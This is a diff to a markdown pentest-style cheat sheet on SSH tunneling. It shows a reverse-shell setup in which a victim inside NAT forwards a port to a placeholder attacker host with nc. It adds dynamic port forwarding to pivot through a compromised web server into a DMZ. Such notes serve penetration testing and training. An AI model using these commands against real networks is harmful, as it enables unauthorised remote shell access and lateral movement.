@@ -10,3 +10,7 @@ Access to <local PC port>, then being forward to <tunnel-gateway-port> of <<tunn
 For reverse shell listenner
 * Victim inside NAT: `ssh <remote-attacker-ip> -R <remote-attacker-port>:<local-victim-host>:<local-victim-port>`
 * Attacker outside NAT: `nc 127.0.0.1 remote-attacker-port`
+
+## Dynamic port forwarding
+To tunnel all incoming traffic to any host in the DMZ network, through the compromised web server.
+* `ssh -D <local proxy port> -p <remote port> <target>`
